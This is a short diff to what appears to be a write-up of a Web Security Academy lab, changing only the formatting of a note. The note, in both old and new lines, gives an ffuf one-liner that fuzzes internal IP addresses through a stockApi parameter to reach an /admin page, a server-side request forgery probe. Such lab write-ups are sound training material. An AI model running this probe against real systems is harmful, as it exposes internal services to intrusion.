@@ -82,9 +82,9 @@
     deactivate
     ```
 
-    > NOTE:
-    > heres a one liner :trol:
-    > `ffuf -w ips.txt:IP -u https://0ada0046049eb98583fd5c5600e6001d.web-security-academy.net/product/stock -d "stockApi=http://IP:8080/admin" -fc 500`
+    > NOTE:<br>
+    > heres a one liner LOLOLOL <br>
+    > `ffuf -w ips.txt:IP -u https://0ada0046049eb98583fd5c5600e6001d.web-security-academy.net/product/stock -d "stockApi=http://IP:8080/admin" -fc 500`<br>
     > `ips.txt` is a custom wordlist for ip addresses.
 
 </details>
